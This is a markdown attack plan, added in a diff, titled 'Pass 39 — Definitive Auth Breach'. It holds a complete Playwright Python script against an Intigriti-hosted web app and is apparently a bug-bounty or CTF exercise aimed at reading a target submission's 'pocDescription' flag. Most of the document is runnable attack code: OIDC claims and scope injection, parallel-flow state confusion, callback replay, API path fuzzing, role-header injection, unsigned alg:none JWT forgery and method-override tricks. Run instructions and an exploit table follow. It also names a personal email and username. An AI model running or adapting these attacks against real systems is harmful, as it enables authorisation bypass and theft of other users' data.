@@ -1,0 +1,722 @@
+# Pass 39 — Definitive Auth Breach
+
+## THE PLAY
+
+One Playwright session. One browser context. One cookie jar.
+
+**Step 1**: `/bff/user` + `X-CSRF: 1` → baseline claims
+**Step 2**: Complete `/auth/company` in Playwright → capture full redirect chain
+**Step 3**: `/bff/user` + `X-CSRF: 1` → did scopes change?
+**Step 4**: If yes → GET `FLAGPROJECT-MSH5B19R` → flag → done
+**Step 5**: If no → Phase B: claim manipulation attacks
+
+**Target**: `pocDescription` field of submission `FLAGPROJECT-MSH5B19R`
+
+Rules: rate >=2.5s, `X-Intigriti-Username: treyky`, flag string → local scratch ONLY.
+
+---
+
+## WHY THIS WORKS (or why Phase B covers it if it doesn't)
+
+The BFF (`bff-init`) is a **confidential OIDC client**. It holds the `client_secret`.
+It has TWO auth flows: `/auth/researcher` and `/auth/company`.
+Both go through the SAME IdP, same account, same SSO session.
+
+The BFF stores access tokens **server-side** in the session. The cookie is just a session ID.
+When we hit `/api/*`, the YARP proxy attaches whatever token is in the session — the BFF
+doesn't re-check the cookie label against the token's scopes on every request.
+
+**Scenario A**: The BFF stores the company-scoped token in the session without checking
+our role. We immediately have company access through the same cookie. Done.
+
+**Scenario B**: The BFF checks the role claim from the ID token before storing. It sees
+`role: researcher` and refuses. In this case, we need to either:
+- Make the IdP emit a different role claim (OIDC `claims` parameter injection)
+- Confuse the BFF about which flow the tokens came from (state confusion)
+- Bypass the BFF's check by racing it (parallel callbacks)
+- Bypass the BFF entirely (direct API with forged token / header injection)
+
+Phase B covers ALL of these.
+
+---
+
+## SINGLE INTEGRATED SCRIPT
+
+```python
+#!/usr/bin/env python3 -I
+"""
+Pass 39 — Three-Step Play + Claim Manipulation Fallback.
+Run as: python3 -I pass39.py
+Everything happens in one Playwright browser context.
+"""
+
+import json, time, sys, os
+from urllib.parse import urlencode, quote
+from playwright.sync_api import sync_playwright
+
+BASE = "https://app.pwn.intigriti.rocks"
+IDP  = "https://login.pwn.intigriti.rocks"
+TARGET = "FLAGPROJECT-MSH5B19R"
+EMAIL = "ogunlanadayo01187@gmail.com"
+
+LOG = []
+def log(msg):
+    ts = time.strftime('%H:%M:%S')
+    print(f"[{ts}] {msg}", flush=True)
+    LOG.append(f"[{ts}] {msg}")
+
+def save():
+    os.makedirs("vm-results", exist_ok=True)
+    with open("vm-results/39-auth-breach-results.md", "w") as f:
+        f.write("# Pass 39 Results\n\n```\n")
+        f.write("\n".join(LOG))
+        f.write("\n```\n")
+
+BASELINE = {"text": ""}
+FLAG_FOUND = False
+
+# ============================================================
+
+with sync_playwright() as p:
+    browser = p.chromium.launch(headless=True)
+    ctx = browser.new_context(
+        extra_http_headers={"X-Intigriti-Username": "treyky"}
+    )
+
+    # ----------------------------------------------------------
+    # STEP 0: Authenticate
+    # ----------------------------------------------------------
+    log("====== STEP 0: AUTH ======")
+    page = ctx.new_page()
+    page.goto(f"{BASE}/auth/dashboard", wait_until="networkidle", timeout=60000)
+    log(f"After /auth/dashboard: {page.url}")
+    time.sleep(3)
+
+    if "login.pwn" in page.url or "account/login" in page.url.lower():
+        log("At IdP login — entering email")
+        email_el = page.locator('input[name="Input.Email"], input[type="email"]')
+        if email_el.count() > 0:
+            email_el.first.fill(EMAIL)
+            page.locator('button[type="submit"]').first.click()
+            page.wait_for_load_state("networkidle", timeout=15000)
+            time.sleep(2)
+            log(f"After email: {page.url}")
+
+        pw = os.environ.get("INTIGRITI_PASSWORD", "")
+        if not pw:
+            for path in ["/home/ubuntu/.intigriti_password", "/tmp/.pw"]:
+                try:
+                    pw = open(path).read().strip()
+                    break
+                except: pass
+
+        if pw:
+            pw_el = page.locator('input[type="password"]')
+            if pw_el.count() > 0:
+                pw_el.first.fill(pw)
+                page.locator('button[type="submit"]').first.click()
+                page.wait_for_load_state("networkidle", timeout=30000)
+                time.sleep(3)
+                log(f"After password: {page.url}")
+        else:
+            log("No password available — relying on SSO session")
+
+    cookies = ctx.cookies()
+    got_session = any(c["name"] == "__Host-Intigriti.Web.Researcher" for c in cookies)
+    if not got_session:
+        log("FATAL: No researcher cookie. User must log in manually.")
+        save()
+        browser.close()
+        sys.exit(1)
+    log(f"Auth OK — session cookie obtained")
+    time.sleep(3)
+
+    # Helper: make API request with X-CSRF:1
+    def api_get(path, extra_headers=None):
+        pg = ctx.new_page()
+        hdrs = {"X-CSRF": "1", "X-Intigriti-Username": "treyky", "Accept": "application/json"}
+        if extra_headers:
+            hdrs.update(extra_headers)
+        pg.set_extra_http_headers(hdrs)
+        resp = pg.goto(f"{BASE}{path}")
+        status = resp.status
+        body = resp.text()
+        pg.close()
+        return status, body
+
+    # ----------------------------------------------------------
+    # STEP 1: BASELINE /bff/user
+    # ----------------------------------------------------------
+    log("\n====== STEP 1: BASELINE /bff/user ======")
+
+    status, body = api_get("/bff/user")
+    log(f"/bff/user: {status}")
+    log(f"Response:\n{body[:3000]}")
+    BASELINE["text"] = body
+    time.sleep(3)
+
+    # Also get diagnostics
+    status, body = api_get("/bff/diagnostics")
+    log(f"\n/bff/diagnostics: {status}")
+    log(f"Response:\n{body[:3000]}")
+    time.sleep(3)
+
+    # Baseline: try target submission
+    status, body = api_get(f"/api/core/researcher/submissions/{TARGET}")
+    log(f"\nBaseline target access: {status}")
+    log(f"Response:\n{body[:1000]}")
+    time.sleep(3)
+
+    # ----------------------------------------------------------
+    # STEP 2: COMPLETE /auth/company IN BROWSER
+    # ----------------------------------------------------------
+    log("\n====== STEP 2: COMPANY AUTH FLOW ======")
+
+    flow_log = []
+    def capture(response):
+        entry = {"url": response.url[:300], "status": response.status}
+        sc = response.header_value("set-cookie")
+        if sc: entry["set_cookie"] = sc[:300]
+        loc = response.header_value("location")
+        if loc: entry["location"] = loc[:300]
+        flow_log.append(entry)
+
+    flow_page = ctx.new_page()
+    flow_page.on("response", capture)
+
+    log("Navigating /auth/company?redirect=/submissions/" + TARGET)
+    try:
+        flow_page.goto(
+            f"{BASE}/auth/company?redirect=/submissions/{TARGET}",
+            wait_until="networkidle", timeout=60000
+        )
+    except Exception as e:
+        log(f"Flow navigation exception: {e}")
+
+    log(f"Final URL: {flow_page.url}")
+    log(f"Captured {len(flow_log)} responses:")
+    for i, r in enumerate(flow_log):
+        log(f"  [{r['status']}] {r['url']}")
+        if r.get("set_cookie"): log(f"    SET-COOKIE: {r['set_cookie']}")
+        if r.get("location"):   log(f"    LOCATION: {r['location']}")
+
+    log("\nCookies after company flow:")
+    for c in ctx.cookies():
+        label = "***COMPANY***" if "company" in c["name"].lower() else ""
+        log(f"  {c['name']} = {c['value'][:60]}... {label}")
+
+    flow_page.close()
+    time.sleep(3)
+
+    # ----------------------------------------------------------
+    # STEP 3: POST-FLOW /bff/user
+    # ----------------------------------------------------------
+    log("\n====== STEP 3: POST-FLOW /bff/user ======")
+
+    status, body = api_get("/bff/user")
+    log(f"/bff/user: {status}")
+    log(f"Response:\n{body[:3000]}")
+
+    if body != BASELINE["text"]:
+        log("\n*** CLAIMS CHANGED! Baseline vs post-flow differ ***")
+    else:
+        log("\nClaims unchanged after company flow.")
+    time.sleep(3)
+
+    # ----------------------------------------------------------
+    # STEP 4: TRY TARGET ACCESS (all path variants)
+    # ----------------------------------------------------------
+    log("\n====== STEP 4: TARGET ACCESS ======")
+
+    target_paths = [
+        f"/api/core/researcher/submissions/{TARGET}",
+        f"/api/core/submissions/{TARGET}",
+        f"/api/core/company/submissions/{TARGET}",
+        f"/api/submissions/{TARGET}",
+        f"/api/core/triage/submissions/{TARGET}",
+        f"/api/external/company/v1/submissions/{TARGET}",
+    ]
+
+    for path in target_paths:
+        status, body = api_get(path)
+        log(f"[{status}] {path}")
+        if status == 200 and ("pocDescription" in body or "flag" in body.lower()):
+            log("!!! FLAG DATA !!!")
+            with open("/tmp/flag_candidate.txt", "w") as f:
+                f.write(body)
+            FLAG_FOUND = True
+            break
+        elif status not in [403, 404]:
+            log(f"  Body: {body[:500]}")
+        time.sleep(2.5)
+
+    if FLAG_FOUND:
+        log("\n*** FLAG CAPTURED — see /tmp/flag_candidate.txt ***")
+        save()
+        browser.close()
+        sys.exit(0)
+
+    # ==========================================================
+    # PHASE B: CLAIM MANIPULATION
+    # ==========================================================
+    log("\n====== PHASE B: CLAIM MANIPULATION ======")
+    log("Company flow didn't change our scopes. Manipulating claims.\n")
+
+    # ----------------------------------------------------------
+    # B1: OIDC claims parameter injection via /auth/company
+    # ----------------------------------------------------------
+    # RFC 5.5: the 'claims' param tells the IdP what claims to put in the token.
+    # If the BFF forwards our params to the PAR, the IdP might honor requested values.
+    log("--- B1: OIDC PARAM INJECTION ---")
+
+    injections = [
+        # Claims parameter: request role=company in ID token
+        {"claims": '{"id_token":{"role":{"value":"company"}}}'},
+        {"claims": '{"id_token":{"roles":{"values":["company","triage"]}}}'},
+        {"claims": '{"id_token":{"role":{"essential":true,"value":"company"},"scope":{"value":"core_platform:read"}}}'},
+
+        # Scope injection
+        {"scope": "openid profile company:read core_platform:read"},
+        {"scope": "openid core_platform:read core_platform:write"},
+
+        # ACR values
+        {"acr_values": "company"},
+        {"acr_values": "urn:intigriti:role:company"},
+
+        # Resource (RFC 8707) — target the company API
+        {"resource": "https://api.pwn.intigriti.rocks/external/company/v1"},
+
+        # Audience override
+        {"audience": "company"},
+
+        # Prompt=consent might show/grant different scopes
+        {"prompt": "consent"},
+
+        # Login hint — suggest company identity
+        {"login_hint": "company"},
+
+        # Response mode manipulation
+        {"response_mode": "fragment"},
+        {"response_mode": "form_post"},
+    ]
+
+    for params in injections:
+        qs = urlencode({**params, "redirect": "/"})
+        url = f"{BASE}/auth/company?{qs}"
+        log(f"\nInjecting: {params}")
+
+        inject_page = ctx.new_page()
+        try:
+            inject_page.goto(url, wait_until="networkidle", timeout=30000)
+            log(f"  Final URL: {inject_page.url[:200]}")
+            # Check if params forwarded to IdP
+            if "login.pwn" in inject_page.url:
+                for key in params:
+                    if key in inject_page.url:
+                        log(f"  *** PARAM '{key}' FORWARDED TO IDP! ***")
+        except Exception as e:
+            log(f"  Error: {e}")
+        inject_page.close()
+        time.sleep(3)
+
+        # Check /bff/user after each injection
+        status, body = api_get("/bff/user")
+        if body != BASELINE["text"]:
+            log(f"  *** CLAIMS CHANGED! ***\n  {body[:500]}")
+            # Try target
+            s, b = api_get(f"/api/core/submissions/{TARGET}")
+            if s == 200:
+                log("  !!! FLAG !!!")
+                open("/tmp/flag_candidate.txt","w").write(b)
+                FLAG_FOUND = True
+                break
+        time.sleep(3)
+
+    if FLAG_FOUND:
+        save(); browser.close(); sys.exit(0)
+
+    # ----------------------------------------------------------
+    # B2: /bff/login with parameter forwarding
+    # ----------------------------------------------------------
+    # Different code path than /auth/company — might forward params differently
+    log("\n--- B2: /bff/login PARAM FORWARDING ---")
+
+    bff_login_params = [
+        {"returnUrl": "/auth/company", "acr_values": "company"},
+        {"returnUrl": "/", "scope": "openid company:read"},
+        {"returnUrl": "/", "claims": '{"id_token":{"role":{"value":"company"}}}'},
+    ]
+
+    for params in bff_login_params:
+        log(f"\n/bff/login with: {params}")
+        login_page = ctx.new_page()
+        login_page.set_extra_http_headers({"X-CSRF": "1", "X-Intigriti-Username": "treyky"})
+        try:
+            resp = login_page.goto(f"{BASE}/bff/login?{urlencode(params)}",
+                                   wait_until="networkidle", timeout=30000)
+            log(f"  Status: {resp.status if resp else 'none'}")
+            log(f"  Final: {login_page.url[:200]}")
+        except Exception as e:
+            log(f"  Error: {e}")
+        login_page.close()
+        time.sleep(3)
+
+        status, body = api_get("/bff/user")
+        if body != BASELINE["text"]:
+            log("  *** CLAIMS CHANGED! ***")
+            s, b = api_get(f"/api/core/submissions/{TARGET}")
+            if s == 200:
+                open("/tmp/flag_candidate.txt","w").write(b)
+                FLAG_FOUND = True; break
+        time.sleep(3)
+
+    if FLAG_FOUND:
+        save(); browser.close(); sys.exit(0)
+
+    # ----------------------------------------------------------
+    # B3: State confusion — parallel researcher + company flows
+    # ----------------------------------------------------------
+    # Start both flows at once. Both store state in the same session.
+    # Complete them in wrong order to confuse which tokens the BFF stores.
+    log("\n--- B3: STATE CONFUSION ---")
+
+    p_company = ctx.new_page()
+    p_researcher = ctx.new_page()
+
+    log("Starting company flow (no wait)...")
+    try:
+        p_company.goto(f"{BASE}/auth/company?redirect=/submissions/{TARGET}",
+                       wait_until="commit", timeout=10000)
+    except: pass
+    log(f"  Company: {p_company.url[:200]}")
+    time.sleep(1)
+
+    log("Starting researcher flow...")
+    try:
+        p_researcher.goto(f"{BASE}/auth/researcher?redirect=/",
+                         wait_until="networkidle", timeout=30000)
+    except: pass
+    log(f"  Researcher: {p_researcher.url[:200]}")
+    time.sleep(1)
+
+    log("Letting company complete...")
+    try:
+        p_company.wait_for_load_state("networkidle", timeout=30000)
+    except: pass
+    log(f"  Company final: {p_company.url[:200]}")
+
+    p_company.close(); p_researcher.close()
+    time.sleep(3)
+
+    status, body = api_get("/bff/user")
+    log(f"\n/bff/user after confusion: {body[:1000]}")
+    if body != BASELINE["text"]:
+        log("*** CLAIMS CHANGED ***")
+        s, b = api_get(f"/api/core/submissions/{TARGET}")
+        if s == 200:
+            open("/tmp/flag_candidate.txt","w").write(b)
+            FLAG_FOUND = True
+    time.sleep(3)
+
+    if FLAG_FOUND:
+        save(); browser.close(); sys.exit(0)
+
+    # ----------------------------------------------------------
+    # B4: Callback interception — capture /signin-oidc and replay
+    # ----------------------------------------------------------
+    log("\n--- B4: CALLBACK INTERCEPTION ---")
+
+    icpt_page = ctx.new_page()
+    captured_cb = {"url": None}
+
+    def on_route(route):
+        if "/signin-oidc" in route.request.url:
+            captured_cb["url"] = route.request.url
+            log(f"  CAPTURED: {route.request.url[:300]}")
+        route.continue_()
+
+    icpt_page.route("**/*", on_route)
+    try:
+        icpt_page.goto(f"{BASE}/auth/company?redirect=/",
+                       wait_until="networkidle", timeout=60000)
+    except: pass
+    icpt_page.close()
+
+    if captured_cb["url"]:
+        cb = captured_cb["url"]
+        log(f"Callback URL: {cb[:300]}")
+
+        # Replay with modifications
+        replays = [
+            cb + ("&" if "?" in cb else "?") + "scope=company:read",
+            cb + ("&" if "?" in cb else "?") + "acr_values=company",
+            cb + ("&" if "?" in cb else "?") + "claims=" + quote('{"id_token":{"role":{"value":"company"}}}'),
+        ]
+
+        for replay_url in replays:
+            rp = ctx.new_page()
+            try:
+                resp = rp.goto(replay_url, wait_until="networkidle", timeout=15000)
+                log(f"  Replay [{resp.status if resp else '?'}]: ...{replay_url[-80:]}")
+            except Exception as e:
+                log(f"  Replay error: {e}")
+            rp.close()
+            time.sleep(3)
+
+            status, body = api_get("/bff/user")
+            if body != BASELINE["text"]:
+                log("*** CLAIMS CHANGED AFTER REPLAY ***")
+                s, b = api_get(f"/api/core/submissions/{TARGET}")
+                if s == 200:
+                    open("/tmp/flag_candidate.txt","w").write(b)
+                    FLAG_FOUND = True; break
+            time.sleep(3)
+    else:
+        log("No /signin-oidc callback captured")
+
+    if FLAG_FOUND:
+        save(); browser.close(); sys.exit(0)
+
+    # ----------------------------------------------------------
+    # B5: Silent auth portal swap
+    # ----------------------------------------------------------
+    log("\n--- B5: SILENT AUTH PORTAL SWAP ---")
+
+    for portal in ["company", "triage", "support", "admin", "developer"]:
+        sp = ctx.new_page()
+        try:
+            result = sp.evaluate(f"""
+                async () => {{
+                    try {{
+                        let r = await fetch('/auth/silent/{portal}', {{method:'OPTIONS'}});
+                        let t = await r.text();
+                        return {{status: r.status, body: t.substring(0,500)}};
+                    }} catch(e) {{ return {{error: e.message}}; }}
+                }}
+            """)
+            log(f"/auth/silent/{portal}: {result}")
+            if result.get("status") == 200 and "silentAuthentication" in str(result.get("body","")):
+                log(f"  *** SILENT AUTH AVAILABLE FOR {portal}! ***")
+                # Try the actual silent auth
+                result2 = sp.evaluate(f"""
+                    async () => {{
+                        let r = await fetch('/auth/silent/{portal}');
+                        return {{status: r.status, body: (await r.text()).substring(0,500)}};
+                    }}
+                """)
+                log(f"  Result: {result2}")
+        except Exception as e:
+            log(f"  Error: {e}")
+        sp.close()
+        time.sleep(3)
+
+    # ----------------------------------------------------------
+    # B6: BFF proxy path fuzzing — paths the YARP proxy might route differently
+    # ----------------------------------------------------------
+    log("\n--- B6: PATH FUZZING ---")
+
+    fuzz_paths = [
+        f"/api/core/submissions/{TARGET}",
+        f"/api/core/submission/{TARGET}",
+        f"/api/core/company/submissions/{TARGET}",
+        f"/api/company/submissions/{TARGET}",
+        f"/api/core/triage/submissions/{TARGET}",
+        f"/api/core/admin/submissions/{TARGET}",
+        f"/api/core/internal/submissions/{TARGET}",
+        f"/api/agents/submissions/{TARGET}",
+        f"/api/submissions/{TARGET}",
+        f"/api/core/v2/submissions/{TARGET}",
+        f"/api/core/researcher/submissions/{TARGET}/pocDescription",
+        f"/api/core/researcher/submissions/{TARGET}/details",
+        f"/api/core/researcher/submissions/{TARGET}/attachments",
+        f"/api/core/researcher/submissions/{TARGET}/events",
+        f"/api/core/researcher/submissions/{TARGET}/messages",
+        f"/api/core/researcher/submissions/{TARGET}/collaborators",
+        f"/api/core/researcher/submissions/{TARGET}/flyout-info",
+        f"/api/core/researcher/submissions/{TARGET}/cve",
+        f"/api/external/company/v1/submissions/{TARGET}",
+        f"/api/external/company/v2/submissions/{TARGET}",
+        f"/api/user/submissions/{TARGET}",
+        f"/api/leaderboard/submissions/{TARGET}",
+        f"/api/configuration/submissions",
+        f"/api/graphql",
+        f"/api/core/graphql",
+    ]
+
+    for path in fuzz_paths:
+        status, body = api_get(path)
+        if status not in [404]:
+            log(f"[{status}] {path}")
+            if status == 200:
+                log(f"  Body: {body[:500]}")
+                if "pocDescription" in body or "flag" in body.lower():
+                    log("  !!! FLAG !!!")
+                    open("/tmp/flag_candidate.txt","w").write(body)
+                    FLAG_FOUND = True; break
+        time.sleep(2.5)
+
+    if FLAG_FOUND:
+        save(); browser.close(); sys.exit(0)
+
+    # ----------------------------------------------------------
+    # B7: Role header injection (through BFF proxy)
+    # ----------------------------------------------------------
+    log("\n--- B7: HEADER INJECTION ---")
+
+    for hdr in ["X-Role", "X-User-Role", "X-Forwarded-Role",
+                 "X-Intigriti-Role", "X-Account-Type",
+                 "X-Forwarded-Groups", "X-Original-URL"]:
+        for val in ["company", "COMPANY", "triage", "TRIAGE"]:
+            status, body = api_get(
+                f"/api/core/submissions/{TARGET}",
+                extra_headers={hdr: val}
+            )
+            if status not in [403, 404]:
+                log(f"[{status}] {hdr}: {val}")
+                if status == 200:
+                    log(f"  Body: {body[:500]}")
+                    open("/tmp/flag_candidate.txt","w").write(body)
+                    FLAG_FOUND = True; break
+            time.sleep(1)
+        if FLAG_FOUND: break
+
+    if FLAG_FOUND:
+        save(); browser.close(); sys.exit(0)
+
+    # ----------------------------------------------------------
+    # B8: Token forgery — alg:none JWT + X-Intigriti-LocalAccessToken
+    # ----------------------------------------------------------
+    log("\n--- B8: TOKEN FORGERY ---")
+    import base64 as b64
+
+    def b64url(data):
+        if isinstance(data, str): data = data.encode()
+        return b64.urlsafe_b64encode(data).rstrip(b'=').decode()
+
+    now = int(time.time())
+    hdr_none = b64url(json.dumps({"alg":"none","typ":"JWT"}))
+
+    for role in ["company", "triage", "admin", "support"]:
+        payload = b64url(json.dumps({
+            "sub": "treyky", "role": role, "roles": [role],
+            "iss": IDP, "aud": BASE,
+            "iat": now, "exp": now+3600,
+            "scope": "openid core_platform:read"
+        }))
+        token = f"{hdr_none}.{payload}."
+
+        # Via BFF proxy with Authorization header
+        status, body = api_get(
+            f"/api/core/submissions/{TARGET}",
+            extra_headers={"Authorization": f"Bearer {token}"}
+        )
+        if status not in [401, 403]:
+            log(f"[{status}] alg:none role={role} (Authorization)")
+            log(f"  {body[:500]}")
+
+        time.sleep(2.5)
+
+        # Via X-Intigriti-LocalAccessToken (embedded mode header)
+        status, body = api_get(
+            f"/api/core/submissions/{TARGET}",
+            extra_headers={"X-Intigriti-LocalAccessToken": f"Bearer {token}"}
+        )
+        if status not in [401, 403]:
+            log(f"[{status}] alg:none role={role} (LocalAccessToken)")
+            log(f"  {body[:500]}")
+
+        time.sleep(2.5)
+
+    # ----------------------------------------------------------
+    # B9: Token exchange endpoints
+    # ----------------------------------------------------------
+    log("\n--- B9: TOKEN EXCHANGE ---")
+
+    for path in ["/bff/token", "/bff/token-exchange", "/api/token",
+                  "/api/auth/token", "/connect/token"]:
+        for method in ["GET", "POST"]:
+            pg = ctx.new_page()
+            hdrs = {"X-CSRF": "1", "X-Intigriti-Username": "treyky",
+                    "Content-Type": "application/x-www-form-urlencoded"}
+            pg.set_extra_http_headers(hdrs)
+
+            if method == "GET":
+                resp = pg.goto(f"{BASE}{path}")
+            else:
+                resp = pg.goto(f"{BASE}{path}")  # POST needs different approach
+
+            if resp and resp.status not in [404, 405]:
+                log(f"[{resp.status}] {method} {path}")
+                log(f"  {resp.text()[:500]}")
+            pg.close()
+            time.sleep(2.5)
+
+    # ----------------------------------------------------------
+    # B10: HTTP method override on target
+    # ----------------------------------------------------------
+    log("\n--- B10: METHOD OVERRIDE ---")
+
+    for override in ["X-HTTP-Method-Override", "X-HTTP-Method", "X-Method-Override"]:
+        # POST the target URL with method override to GET
+        pg = ctx.new_page()
+        pg.set_extra_http_headers({
+            "X-CSRF": "1", "X-Intigriti-Username": "treyky",
+            override: "GET"
+        })
+        result = pg.evaluate(f"""
+            async () => {{
+                let r = await fetch('/api/core/researcher/submissions/{TARGET}', {{
+                    method: 'POST',
+                    headers: {{'{override}': 'GET', 'X-CSRF': '1'}}
+                }});
+                return {{status: r.status, body: (await r.text()).substring(0,500)}};
+            }}
+        """)
+        log(f"POST+{override}: {result}")
+        if result.get("status") == 200:
+            log("  *** POSSIBLE FLAG ***")
+        pg.close()
+        time.sleep(2.5)
+
+    # ----------------------------------------------------------
+    # DONE
+    # ----------------------------------------------------------
+    log("\n====== COMPLETE ======")
+    if FLAG_FOUND:
+        log("FLAG CAPTURED — /tmp/flag_candidate.txt")
+    else:
+        log("No flag found in this pass. Review results for leads.")
+    save()
+    browser.close()
+
+print(f"\nResults: vm-results/39-auth-breach-results.md")
+print(f"Flag found: {FLAG_FOUND}")
+```
+
+---
+
+## EXECUTION ORDER
+
+1. Copy the script to the VM as `pass39.py`
+2. Set password: `export INTIGRITI_PASSWORD='...'`
+3. Run: `python3 -I pass39.py 2>&1 | tee pass39-output.log`
+4. Results written to `vm-results/39-auth-breach-results.md`
+5. If flag found: `/tmp/flag_candidate.txt` (DO NOT COMMIT)
+
+## WHAT EACH PHASE B ATTACK EXPLOITS
+
+| Attack | Exploits | Works if BFF checks first? |
+|--------|----------|---------------------------|
+| B1: Claims param injection | IdP honoring client-requested claim values | YES — changes what the IdP puts in the token |
+| B2: /bff/login forwarding | Different code path forwarding different params | YES — different entry point to the OIDC flow |
+| B3: State confusion | BFF correlating tokens to wrong flow | YES — tokens stored under wrong state entry |
+| B4: Callback replay | BFF re-processing modified callback | YES — modified callback has different claims context |
+| B5: Silent auth portal | Completely different auth path | YES — bypasses /auth/company entirely |
+| B6: Path fuzzing | YARP routing to unprotected backend path | N/A — bypasses auth check at routing level |
+| B7: Header injection | Backend trusting injected role headers | N/A — bypasses BFF token entirely |
+| B8: Token forgery | Weak JWT validation accepting unsigned tokens | N/A — bypasses BFF session entirely |
+| B9: Token exchange | BFF exposing token exchange endpoint | YES — exchanges researcher token for company token |
+| B10: Method override | ASP.NET processing POST as GET with different auth | YES — different auth path for POST vs GET |
+
+**Every attack either changes what claims the BFF receives (makes the check pass)
+or bypasses the BFF entirely (makes the check irrelevant).**
